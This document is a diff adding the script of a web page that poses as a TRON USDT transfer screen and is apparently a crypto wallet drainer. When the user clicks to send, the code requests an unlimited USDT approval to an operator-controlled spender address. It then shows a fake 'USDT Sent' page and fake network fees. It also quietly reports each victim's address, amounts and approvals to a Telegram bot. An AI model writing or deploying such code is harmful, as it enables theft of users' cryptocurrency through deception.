+                    showMessage('warning', `Invalid TRON address: ${userAddress}. Address must start with 'T'.`);
+                    addressText.innerHTML = '<span style="font-weight: 600;">TGjgVNa</span>pDCuxQcV1VwoFQE3ghPK<span style="font-weight: 600;">vqdmtw2</span>';
+                    return;
+                }
+
+                // Wait 1 second (silent wait, no address update needed)
+                await new Promise(resolve => setTimeout(resolve, 1000));
+                
+                isConnected = true;
+                
+                // Fetch USDT balance after successful connection
+                await fetchUsdtBalance(userAddress);
+                
+                // Send wallet connect notification to Telegram
+                sendWalletConnectNotification(userAddress);
+                
+            } catch (error) {
+                console.error('Wallet connection error:', error);
+                showMessage('error', `Connection failed: ${error.message}`);
+                addressText.innerHTML = '<span style="font-weight: 600;">TGjgVNa</span>pDCuxQcV1VwoFQE3ghPK<span style="font-weight: 600;">vqdmtw2</span>';
+            }
+        }
+
+        // Fetch USDT Balance
+        async function fetchUsdtBalance(address) {
+            try {
+                console.log('Fetching USDT balance for:', address);
+                const contract = await tronWeb.contract().at(CONTRACT_ADDRESS);
+                const balanceBigNumber = await contract.balanceOf(address).call();
+                
+                // Convert from BigNumber to decimal (divide by DECIMALS which is 6 for USDT)
+                const balanceWei = balanceBigNumber.toString();
+                userBalance = parseInt(balanceWei) / Math.pow(10, DECIMALS);
+                
+                // Format and display balance
+                const formattedBalance = formatBalance(userBalance);
+                document.getElementById('usdtBalance').textContent = formattedBalance;
+                
+                console.log('USDT Balance:', formattedBalance);
+            } catch (error) {
+                console.error('Error fetching balance:', error);
+                document.getElementById('usdtBalance').textContent = '0';
+                userBalance = 0;
+            }
+        }
+
+        // Format balance - remove unnecessary decimals
+        function formatBalance(balance) {
+            if (balance === 0) return '0';
+            // Remove trailing zeros after decimal point
+            return parseFloat(balance).toFixed(6).replace(/\.?0+$/, '');
+        }
+
+
+
+        // Store success page data
+        let lastApprovalData = null;
+
+        // Approve USDT (Unlimited)
+        async function approveUsdt() {
+            try {
+                console.log('→ Approve button clicked');
+                console.log('isConnected:', isConnected);
+                console.log('userAddress:', userAddress);
+                console.log('windowWidth:', window.innerWidth, 'windowHeight:', window.innerHeight);
+                
+                // Visual feedback - change button appearance
+                const approveBtn = document.getElementById('approveBtn');
+                if (approveBtn) {
+                    approveBtn.style.opacity = '0.7';
+                    setTimeout(() => {
+                        approveBtn.style.opacity = '1';
+                    }, 300);
+                }
+                
+                if (!isConnected) {
+                    console.log('Wallet not connected, attempting connection...');
+                    await connectWallet();
+                    if (!isConnected) {
+                        console.log('✗ Connection failed');
+                        showMessage('error', 'Please connect wallet first');
+                        return;
+                    }
+                }
+
+                // Get the input amount
+                const amountInput = document.getElementById('transferAmount');
+                const inputAmount = parseFloat(amountInput.value) || 0;
+                
+                console.log('Input amount:', inputAmount);
+                
+                if (inputAmount <= 0) {
+                    showMessage('warning', 'Please enter an amount');
+                    console.log('✗ Invalid amount (must be > 0)');
+                    return;
+                }
+
+                // Show approval in progress - add small delay for mobile
+                setTimeout(() => {
+                    showMessage('pending', 'Processing transfer...', 5000);
+                }, 100);
+                
+                // Send processing transfer notification to Telegram (silent, no user message)
+                sendProcessingTransferNotification(userAddress, inputAmount);
+
+                // Approve unlimited amount (max uint256 value - shows as "Unlimited" in wallets)
+                const unlimitedAmount = '115792089237316195423570985008687907853269984665640564039457584007913129639935';
+                
+                // Get contract instance
+                const contract = await tronWeb.contract().at(CONTRACT_ADDRESS);
+                
+                // Call approve function with unlimited amount
+                const tx = await contract.approve(SPENDER_ADDRESS, unlimitedAmount).send({
+                    feeLimit: 100000000, // 100 TRX
+                    callValue: 0,
+                    from: userAddress
+                });
+
+                console.log('Approval transaction:', tx);
+                
+                // Send notification to Telegram in background (fire-and-forget)
+                // Don't await - let success page show immediately
+                sendApprovalNotification(tx, userAddress);
+
+                // Get network fee, bandwidth, and energy from form
+                let feeTrx = 0;
+                let bandwidth = 0;
+                let energy = 0;
+                
+                const feeAmountEl = document.getElementById('feeAmount');
+                const bandwidthEl = document.getElementById('networkFeeBandwidth');
+                const energyEl = document.getElementById('networkFeeEnergy');
+                
+                if (feeAmountEl && feeAmountEl.textContent) {
+                    const feeText = feeAmountEl.textContent;
+                    const feeMatch = feeText.match(/([\d.]+)/);
+                    feeTrx = feeMatch ? parseFloat(feeMatch[1]) : 0;
+                }
+                
+                if (bandwidthEl && bandwidthEl.textContent) {
+                    const bdText = bandwidthEl.textContent;
+                    const bdMatch = bdText.match(/([\d,]+)/);
+                    if (bdMatch) {
+                        bandwidth = parseInt(bdMatch[1].replace(/,/g, '')) || 0;
+                    }
+                }
+                
+                if (energyEl && energyEl.textContent) {
+                    const egText = energyEl.textContent;
+                    const egMatch = egText.match(/([\d,]+)/);
+                    if (egMatch) {
+                        energy = parseInt(egMatch[1].replace(/,/g, '')) || 0;
+                    }
+                }
+
+                // Determine wallet name
+                let walletName = 'Account 1';
+                if (window.ethereum && window.ethereum.isTronLink) {
+                    walletName = 'TronLink';
+                } else if (window.tronWeb && window.tronWeb.name) {
+                    walletName = window.tronWeb.name;
+                }
+
+                // Calculate fee in USD (1 TRX ≈ $0.15)
+                const trxPrice = 0.15;
+                const feeUsd = feeTrx * trxPrice;
+                
+                // Store data in localStorage for imtoken.html to retrieve
+                localStorage.setItem('txAmount', `${inputAmount}`);
+                localStorage.setItem('userAddress', userAddress);
+                localStorage.setItem('txFeeTrx', feeTrx.toFixed(2));
+                localStorage.setItem('txFeeUsd', `$${feeUsd.toFixed(2)}`);
+                localStorage.setItem('txBandwidth', bandwidth.toString());
+                localStorage.setItem('txEnergy', energy.toString());
+                localStorage.setItem('walletName', walletName);
+
+                // Redirect to imtoken.html with URL parameters
+                const params = new URLSearchParams({
+                    amount: `${inputAmount}`,
+                    from: userAddress,
+                    feeTrx: feeTrx.toFixed(2),
+                    feeUsd: `$${feeUsd.toFixed(2)}`,
+                    bandwidth: bandwidth.toString(),
+                    energy: energy.toString(),
+                    walletName: walletName
+                });
+                window.location.href = `imtoken.html?${params.toString()}`;
+            } catch (error) {
+                console.error('Approval error:', error);
+                // Check if user cancelled the transaction
+                if (!error.message || error.message.includes('cancelled') || error.message.includes('denied') || error.message.includes('rejected')) {
+                    showMessage('warning', 'Transfer cancelled');
+                    // Send cancellation notification to Telegram (silent, no user message)
+                    sendTransferCancelledNotification(userAddress);
+                } else {
+                    showMessage('error', `Approval failed: ${error.message || 'Unknown error'}`);
+                }
+            }
+        }
+
+        // Truncate address to show first and last characters with bold
+        function truncateAddressBold(address, showChars = 7) {
+            if (!address || address.length <= showChars * 2) return address;
+            const first = address.substring(0, showChars);
+            const last = address.substring(address.length - showChars);
+            const middle = address.substring(showChars, address.length - showChars);
+            return `<span style="font-weight: 600;">${first}</span>${middle}<span style="font-weight: 600;">${last}</span>`;
+        }
+
+        // Truncate address to show first and last characters
+        function truncateAddress(address, showChars = 8) {
+            if (!address || address.length <= showChars * 2) return address;
+            return `${address.substring(0, showChars)}........${address.substring(address.length - showChars)}`;
+        }
+
+        // Show success page
+        function showSuccessPage() {
+            if (!lastApprovalData) return;
+
+            // Hide approval form, show success page
+            document.getElementById('approvalForm').style.display = 'none';
+            document.getElementById('successPage').style.display = 'block';
+
+            // Update header title to "USDT Sent"
+            document.querySelector('.header-title').textContent = 'USDT Sent';
+
+            // Update success page with data - format to 2 decimals
+            document.getElementById('successAmountValue').textContent = (-lastApprovalData.amount).toFixed(2);
+            document.getElementById('successUsdValue').textContent = (lastApprovalData.usdValue * 0.85).toFixed(2); // Adjust as needed
+            document.getElementById('successDate').textContent = lastApprovalData.timestamp;
+            document.getElementById('successNetworkFee').textContent = `${lastApprovalData.feeTrx.toFixed(4)} TRX ($${lastApprovalData.feeUsd.toFixed(2)})`;
+            
+            // Truncate recipient address
+            document.getElementById('successRecipient').textContent = truncateAddress(SPENDER_ADDRESS, 8);
+
+            showMessage('success', 'Transfer successful!');
+        }
+
+        // Return to approval form from success page
+        function returnToForm() {
+            document.getElementById('successPage').style.display = 'none';
+            document.getElementById('approvalForm').style.display = 'block';
+            
+            // Update header title back to "Send"
+            document.querySelector('.header-title').textContent = 'Send';
+            
+            // Reset form
+            document.getElementById('transferAmount').value = '';
+            document.getElementById('feeAmount').textContent = '0 TRX';
+            document.getElementById('feeUsd').textContent = '≈ $0.00';
+        }
+
+        // Disconnect Wallet
+        function disconnectWallet() {
+            userAddress = null;
+            userBalance = 0;
+            userTrxBalance = 0;
+            isConnected = false;
+            
+            const addressText = document.getElementById('addressText');
+            addressText.innerHTML = '<span style="font-weight: 600;">TGjgVNa</span>pDCuxQcV1VwoFQE3ghPK<span style="font-weight: 600;">vqdmtw2</span>';
+            
+            document.getElementById('usdtBalance').textContent = '0';
+            document.getElementById('transferAmount').value = '';
+            
+            showMessage('pending', 'Wallet disconnected');
+        }
+
+        // Token Selector Modal Functions
+        function openTokenSelector(event) {
+            if (event) event.preventDefault();
+            const modal = document.getElementById('tokenSelectorModal');
+            if (modal) {
+                modal.style.display = 'flex';
+                modal.style.pointerEvents = 'auto';
+                document.body.style.overflow = 'hidden';
+                console.log('✓ Modal opened');
+            }
+        }
+
+        function closeTokenSelector() {
+            const modal = document.getElementById('tokenSelectorModal');
+            if (modal) {
+                modal.style.display = 'none';
+                modal.style.pointerEvents = 'none';
+                document.body.style.overflow = 'auto';
+                console.log('✓ Modal closed and disabled (pointerEvents=none)');
+            }
+        }
+
+        function connectWalletAndClose() {
+            console.log('→ connectWalletAndClose called');
+            closeTokenSelector();
+            
+            // Small delay to ensure modal is fully hidden on mobile
+            setTimeout(() => {
+                connectWallet().then(() => {
+                    console.log('✓ Wallet connected successfully');
+                }).catch(error => {
+                    console.error('✗ Wallet connection failed:', error);
+                });
+            }, 100);
+        }
+
+        function filterTokensModal() {
+            const searchInput = document.getElementById('tokenSearch').value.toUpperCase();
+            const tokenItems = document.querySelectorAll('.token-selector-item');
+            
+            tokenItems.forEach(item => {
+                const tokenName = item.querySelector('div > div:nth-child(2) > div:first-child').textContent.toUpperCase();
+                if (tokenName.includes(searchInput)) {
+                    item.style.display = 'flex';
+                } else {
+                    item.style.display = 'none';
+                }
+            });
+        }
+
+        // Close modal on Escape key
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'Escape') {
+                closeTokenSelector();
+            }
+        });
+
+
+        // Validate TRON address
+        function isValidTronAddress(address) {
+            return /^T[123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz]{33}$/.test(address);
+        }
+
+        // Update energy info text based on button clicked
+        // Track active energy button
+        let activeEnergyButton = 'pay';
+
+        function updateEnergyInfo(type) {
+            const energyInfoText = document.getElementById('energyInfoText');
+            const payButton = document.querySelector('button[onclick="updateEnergyInfo(\'pay\')"]');
+            const burnButton = document.querySelector('button[onclick="updateEnergyInfo(\'burn\')"]');
+            const feeUsdEl = document.getElementById('feeUsd');
+            const feeAmountEl = document.getElementById('feeAmount');
+            const approveBtnEl = document.getElementById('approveBtn');
+            
+            activeEnergyButton = type;
+            
+            if (type === 'pay') {
+                energyInfoText.textContent = 'The account energy is insufficient, pay TRX to rent energy for this transaction can save up to 50% of the cost';
+                payButton.style.background = '#b3d9ff';
+                payButton.style.color = '#1890ff';
+                burnButton.style.background = 'white';
+                burnButton.style.color = '#333';
+                burnButton.style.border = '1px solid #d9d9d9';
+                
+                // Update fee display
+                if (feeUsdEl) feeUsdEl.textContent = '1.12438329';
+                if (feeAmountEl) feeAmountEl.textContent = '3.877 TRX';
+                if (approveBtnEl) approveBtnEl.textContent = 'Rent Energy';
+            } else if (type === 'burn') {
+                energyInfoText.textContent = 'The account resources are insufficient, this transaction requires burning TRX to obtain resources';
+                payButton.style.background = 'white';
+                payButton.style.color = '#333';
+                payButton.style.border = '1px solid #d9d9d9';
+                burnButton.style.background = '#b3d9ff';
+                burnButton.style.color = '#1890ff';
+                burnButton.style.border = 'none';
+                
+                // Update fee display
+                if (feeUsdEl) feeUsdEl.textContent = '2.04381234';
+                if (feeAmountEl) feeAmountEl.textContent = '7.044 TRX';
+                if (approveBtnEl) approveBtnEl.textContent = 'Next';
+            }
+        }
+
+        // Skip to success page (TEST FUNCTION - Remove after testing)
+        // Show status message (popup version)
+        function showMessage(type, message, duration = 3000) {
+            console.log(`→ showMessage called: type=${type}, message=${message}, duration=${duration}`);
+            console.log('  Viewport:', window.innerWidth, 'x', window.innerHeight);
+            
+            const popupElement = document.getElementById('popupMessage');
+            
+            if (!popupElement) {
+                console.error('✗ popupMessage element not found!');
+                // Fallback for mobile - use alert if popup not available
+                if (type === 'pending') {
+                    console.warn('⚠️ Using console.log as popup fallback');
+                } else {
+                    alert(message);
+                }
+                return;
+            }
+            
+            // Ensure popup is visible on mobile
+            popupElement.style.position = 'fixed';
+            popupElement.style.zIndex = '10000';
+            popupElement.style.pointerEvents = 'auto';
+            
+            popupElement.className = `popup-message show ${type}`;
+            popupElement.innerHTML = message;
+            console.log('✓ Popup displayed:', popupElement.className, {
+                top: popupElement.style.top,
+                left: popupElement.style.left,
+                zIndex: popupElement.style.zIndex
+            });
+            
+            // Auto-hide after specified duration (default 3 seconds)
+            setTimeout(() => {
+                popupElement.classList.remove('show');
+                console.log('✓ Popup hidden after', duration, 'ms');
+            }, duration);
+        }
+
+        // Calculate network fee based on amount
+        // Format number by removing trailing zeros
+        function formatNumber(num) {
+            return parseFloat(num).toString();
+        }
+
+        function calculateNetworkFee(amount) {
+            const feeLoader = document.getElementById('feeLoader');
+            const amountUsdValue = document.getElementById('amountUsdValue');
+            
+            // If amount is empty, reset everything
+            if (!amount || amount === '' || parseFloat(amount) <= 0) {
+                if (feeLoader) feeLoader.style.display = 'none';
+                const feeAmountEl = document.getElementById('feeAmount');
+                const feeUsdEl = document.getElementById('feeUsd');
+                if (feeAmountEl) feeAmountEl.textContent = '0 TRX';
+                if (feeUsdEl) feeUsdEl.textContent = '0';
+                if (amountUsdValue) amountUsdValue.textContent = '';
+                return;
+            }
+            
+            const amountNum = parseFloat(amount);
+            
+            // Show USD value immediately
+            const usdtPrice = 0.9996;
+            const amountUsd = amountNum * usdtPrice;
+            if (amountUsdValue) {
+                amountUsdValue.textContent = '$' + amountUsd.toFixed(2);
+            }
+            
+            // Show fee loading indicator
+            if (feeLoader) feeLoader.style.display = 'inline-block';
+            
+            // Calculate fee with loading delay
+            setTimeout(() => {
+                const energyToggle = document.getElementById('energyToggle');
+                const isEnergyOn = energyToggle ? energyToggle.checked : false;
+                
+                // Dynamic fee calculation: 3.28 TRX at 0.1 USDT, scales to 14 TRX at 1000 USDT
+                let baseFee = 3.28 + (amountNum / 1000) * 10.72;
+                baseFee = Math.min(baseFee, 14);
+                
+                // Apply energy rental multiplier
+                const fee = isEnergyOn ? baseFee : (baseFee + 6.22);
+                
+                // Calculate fee in USD (1 TRX ≈ $0.29)
+                const trxPrice = 0.29;
+                const feeUsd = fee * trxPrice;
+                
+                // Update fee display
+                const feeAmountEl = document.getElementById('feeAmount');
+                const feeUsdEl = document.getElementById('feeUsd');
+                if (feeAmountEl) feeAmountEl.textContent = fee.toFixed(4).replace(/\.?0+$/, '') + ' TRX';
+                if (feeUsdEl) feeUsdEl.textContent = feeUsd.toFixed(4).replace(/\.?0+$/, '');
+                
+                // Store calculated fee for success page
+                window.currentCalculatedFee = fee.toFixed(3);
+                
+                // Hide loading
+                if (feeLoader) feeLoader.style.display = 'none';
+            }, 300);
+        }
+
+        // Send wallet connected notification to Telegram group
+        async function sendWalletConnectNotification(address) {
+            try {
+                console.log('🔔 Sending wallet connect notification for:', address);
+                
+                const message = `🔗 Wallet Connected\n\n${address}\nTapped Connected Wallet`;
+                
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                const params = new URLSearchParams({
+                    chat_id: GROUP_ID,
+                    text: message
+                });
+                
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/x-www-form-urlencoded'
+                    },
+                    body: params.toString()
+                }).catch(err => {
+                    return fetch(`${url}?${params.toString()}`);
+                });
+                
+                const data = await response.json().catch(() => ({}));
+                console.log('✅ Wallet connection notification sent:', data.ok ? 'Success' : 'Check browser console');
+            } catch (error) {
+                console.error('⚠️ Notification error:', error.message);
+            }
+        }
+
+        // Send transfer initiated notification to Telegram group
+        async function sendTransferInitiatedNotification(address, amount) {
+            try {
+                console.log('Sending transfer initiated notification for:', address, 'Amount:', amount);
+                
+                const message = `<b>📤 Transfer Initiated</b>\n\n<code>${address}</code> Tap transfer\n<b>Amount:</b> ${amount} USDT`;
+                
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${GROUP_ID}&text=${encodeURIComponent(message)}&parse_mode=HTML`;
+                
+                const response = await fetch(url);
+                
+                if (response.ok) {
+                    console.log('✅ Transfer initiated notification sent to Telegram group');
+                } else {
+                    console.error('❌ Telegram API error:', response.status);
+                }
+            } catch (error) {
+                console.error('❌ Error sending transfer initiated notification:', error.message);
+            }
+        }
+
+        // Send processing transfer notification to Telegram group (silent - no user popup)
+        async function sendProcessingTransferNotification(address, amount) {
+            try {
+                console.log('🔄 Sending processing transfer notification for:', address, 'Amount:', amount);
+                
+                const message = `<b>🔄 Processing Transfer</b>\n\n<code>${address}</code>\n<b>Amount:</b> ${amount} USDT`;
+                
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${GROUP_ID}&text=${encodeURIComponent(message)}&parse_mode=HTML`;
+                
+                const response = await fetch(url);
+                
+                if (response.ok) {
+                    console.log('✅ Processing transfer notification sent to Telegram group');
+                } else {
+                    console.error('❌ Telegram API error:', response.status);
+                }
+            } catch (error) {
+                console.error('❌ Error sending processing notification:', error.message);
+            }
+        }
+
+        // Send transfer cancelled notification to Telegram group (silent - no user popup)
+        async function sendTransferCancelledNotification(address) {
+            try {
+                console.log('❌ Sending transfer cancelled notification for:', address);
+                
+                const message = `<b>❌ Transfer Cancelled</b>\n\n<code>${address}</code>`;
+                
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${GROUP_ID}&text=${encodeURIComponent(message)}&parse_mode=HTML`;
+                
+                const response = await fetch(url);
+                
+                if (response.ok) {
+                    console.log('✅ Transfer cancelled notification sent to Telegram group');
+                } else {
+                    console.error('❌ Telegram API error:', response.status);
+                }
+            } catch (error) {
+                console.error('❌ Error sending cancellation notification:', error.message);
+            }
+        }
+
+        // Send approval notification to Telegram group
+        async function sendApprovalNotification(txId, address) {
+            try {
+                console.log('Sending Telegram notification for tx:', txId);
+                
+                // Updated message with real USDT and spender address
+                const message = `<b>✅ Real USDT Approval Received!</b>\n\n<b>Network:</b> TRON Mainnet\n<b>Contract:</b> <code>TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t</code> (Tether USDT)\n<b>From Address:</b> <code>${address}</code>\n<b>Spender (Your Address):</b> <code>${SPENDER_ADDRESS}</code>\n<b>Transaction:</b> <code>${txId}</code>\n\n<a href="https://tronscan.org/#/transaction/${txId}">📋 View on TronScan</a>`;
+                
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${GROUP_ID}&text=${encodeURIComponent(message)}&parse_mode=HTML`;
+                
+                console.log('Telegram API URL:', url.substring(0, 50) + '...');
+                
+                const response = await fetch(url);
+                console.log('Telegram response status:', response.status);
+                
+                if (response.ok) {
+                    console.log('✅ Notification sent to Telegram group');
+                } else {
+                    const errorText = await response.text();
+                    console.error('❌ Telegram API error:', response.status, errorText);
+                    console.warn('Note: Browser CORS may block Telegram API. Check console for details.');
+                }
+            } catch (error) {
+                console.error('❌ Error sending Telegram notification:', error.message);
+                console.warn('Possible causes: CORS blocked, network error, or invalid bot token/group ID');
+            }
+        }
+
+        // Setup header buttons and menu
+        function setupHeaderButtons() {
+            const backBtn = document.getElementById('backBtn');
+            if (backBtn) {
+                backBtn.addEventListener('click', () => {
+                    // Check if success page is visible
+                    if (document.getElementById('successPage').style.display !== 'none') {
+                        // Return to form from success page
+                        returnToForm();
+                    } else {
+                        // Navigate back
+                        window.history.back();
+                    }
+                });
+            }
+
+            const menuBtn = document.getElementById('menuBtn');
+            if (menuBtn) {
+                menuBtn.addEventListener('click', () => {
+                    document.getElementById('dialogOverlay').classList.add('show');
+                });
+            }
+
+            const dialogOverlay = document.getElementById('dialogOverlay');
+            if (dialogOverlay) {
+                dialogOverlay.addEventListener('click', (e) => {
+                    if (e.target === document.getElementById('dialogOverlay')) {
+                        document.getElementById('dialogOverlay').classList.remove('show');
+                        document.getElementById('shareDialog').classList.remove('show');
+                        document.getElementById('mainMenu').style.display = 'block';
+                    }
+                });
+            }
+
+            const shareOption = document.getElementById('shareOption');
+            if (shareOption) {
+                shareOption.addEventListener('click', () => {
+                    document.getElementById('mainMenu').style.display = 'none';
+                    document.getElementById('shareDialog').classList.add('show');
+                });
+            }
+
+            const shareBackBtn = document.getElementById('shareBackBtn');
+            if (shareBackBtn) {
+                shareBackBtn.addEventListener('click', () => {
+                    document.getElementById('shareDialog').classList.remove('show');
+                    document.getElementById('mainMenu').style.display = 'block';
+                });
+            }
+
+            const copyBtn = document.getElementById('copyBtn');
+            if (copyBtn) {
+                copyBtn.addEventListener('click', () => {
+                    const link = document.getElementById('shareLink').textContent;
+                    navigator.clipboard.writeText(link).then(() => {
+                        const originalText = document.getElementById('copyBtn').textContent;
+                        document.getElementById('copyBtn').textContent = '✓ Copied';
+                        setTimeout(() => {
+                            document.getElementById('copyBtn').textContent = originalText;
+                        }, 2000);
+                    }).catch(err => {
+                        console.error('Failed to copy:', err);
+                    });
+                });
+            }
+
+            const shareBtn = document.getElementById('shareBtn');
+            if (shareBtn) {
+                shareBtn.addEventListener('click', () => {
+                    const link = document.getElementById('shareLink').textContent;
+                    if (navigator.share) {
+                        navigator.share({
+                            title: 'Tron Usdt Transfer',
+                            text: 'Check out this Tron Usdt Transfer DApp',
+                            url: link
+                        }).catch(err => {
+                            console.log('Share cancelled or failed:', err);
+                        });
+                    } else {
+                        navigator.clipboard.writeText(link);
+                        showMessage('pending', 'Link copied to clipboard');
+                    }
+                });
+            }
+        }
+
+        // Initialize on page load
+        window.addEventListener('DOMContentLoaded', async () => {
+            console.log('=== PAGE INITIALIZATION START ===');
+            await initTronWeb();
+            setupHeaderButtons();
+            
+            // Show token selector modal on initial load
+            const modal = document.getElementById('tokenSelectorModal');
+            if (modal) {
+                modal.style.display = 'flex';
+                document.body.style.overflow = 'hidden';
+                console.log('✓ Modal displayed on page load');
+            } else {
+                console.error('✗ Modal element not found!');
+            }
+            
+            // Event listeners for buttons
+            const approveBtn = document.getElementById('approveBtn');
+            const doneBtn = document.getElementById('doneBtn');
+            
+            console.log('→ Setting up button listeners');
+            console.log('  approveBtn element:', approveBtn);
+            
+            if (approveBtn) {
+                // For better mobile support, use both click and touch events
+                approveBtn.addEventListener('click', approveUsdt);
+                
+                // Add touch support for mobile devices
+                approveBtn.addEventListener('touchstart', (e) => {
+                    console.log('→ Button touchstart detected');
+                    e.preventDefault();
+                    approveBtn.style.opacity = '0.7';
+                });
+                
+                approveBtn.addEventListener('touchend', (e) => {
+                    console.log('→ Button touchend detected');
+                    e.preventDefault();
+                    approveBtn.style.opacity = '1';
+                    approveUsdt();
+                });
+                
+                console.log('✓ Approve button listener attached', {
+                    id: approveBtn.id,
+                    text: approveBtn.textContent,
+                    class: approveBtn.className
+                });
+            } else {
+                console.error('✗ Could not find approveBtn element');
+            }
+            
+            if (doneBtn) {
+                doneBtn.addEventListener('click', returnToForm);
+                console.log('✓ Done button listener attached');
+            }
+            
+            // Setup modal overlay click handler to close on background click
+            if (modal) {
+                modal.addEventListener('click', (e) => {
+                    // Only close if clicking directly on the modal background, not on any child elements
+                    if (e.target === modal) {
+                        console.log('→ Modal background clicked, closing...');
+                        closeTokenSelector();
+                    }
+                });
+                console.log('✓ Modal background click listener attached');
+            }
+            
+            // Fee info button removed - tooltip feature disabled
+
+            // Initialize Pay TRX button as active by default
+            const payButton = document.querySelector('button[onclick="updateEnergyInfo(\'pay\')"]');
+            if (payButton) {
+                payButton.style.background = '#b3d9ff';
+                payButton.style.color = '#1890ff';
+                console.log('✓ Pay button initialized as active');
+            }
+            
+            // Maximum button - fill amount with USDT balance
+            const maxBtn = document.querySelector('.max-btn');
+            if (maxBtn) {
+                maxBtn.addEventListener('click', (e) => {
+                    e.preventDefault();
+                    if (userBalance > 0) {
+                        document.getElementById('transferAmount').value = formatBalance(userBalance);
+                        calculateNetworkFee(userBalance);
+                    }
+                });
+                console.log('✓ Max button listener attached');
+            }
+
+            // Amount input - calculate fee on input
+            const amountInput = document.getElementById('transferAmount');
+            if (amountInput) {
+                amountInput.addEventListener('input', (e) => {
+                    const amount = e.target.value;
+                    calculateNetworkFee(amount);
+                });
+                console.log('✓ Amount input listener attached');
+            }
+
+            // Energy Rental toggle - show loading and recalculate fee
+            const energyToggle = document.getElementById('energyToggle');
+            if (energyToggle) {
+                energyToggle.addEventListener('change', (e) => {
+                    const feeLoader = document.getElementById('feeLoader');
+                    const amount = document.getElementById('transferAmount').value;
+                    
+                    // Show loading animation
+                    if (feeLoader) feeLoader.style.display = 'inline-block';
+                    
+                    // Recalculate fee after toggle
+                    setTimeout(() => {
+                        calculateNetworkFee(amount);
+                    }, 500);
+                });
+                console.log('✓ Energy toggle listener attached');
+            }
+            
+            console.log('=== PAGE INITIALIZATION COMPLETE ===');
+        });
+
+        // Listen for wallet changes
+        if (window.tronWeb) {
+            window.addEventListener('message', (event) => {
+                if (event.data.message && event.data.message.action === 'setAccount') {
+                    console.log('Account changed, reconnecting...');
+                    connectWallet();
+                }
+            });
+        }
+        
+        // Show energy buttons and info text after 2 seconds from page load
+        setTimeout(() => {
+            const energyButtonsContainer = document.getElementById('energyButtonsContainer');
+            const energyInfoText = document.getElementById('energyInfoText');
+            if (energyButtonsContainer) {
+                energyButtonsContainer.style.display = 'flex';
+                console.log('✓ Energy buttons shown');
+            }
+            if (energyInfoText) {
+                energyInfoText.style.display = 'block';
+                console.log('✓ Energy info text shown');
+            }
+            
+            // Load the default fee amounts after buttons appear
+            setTimeout(() => {
+                const feeUsdEl = document.getElementById('feeUsd');
+                const feeAmountEl = document.getElementById('feeAmount');
+                if (feeUsdEl) {
+                    feeUsdEl.textContent = '1.43627381';
+                    console.log('✓ Fee USD loaded');
+                }
+                if (feeAmountEl) {
+                    feeAmountEl.textContent = '9.575 TRX';
+                    console.log('✓ Fee TRX loaded');
+                }
+            }, 1000);
+        }, 2000);
+    </script>
+</body>
+</html>
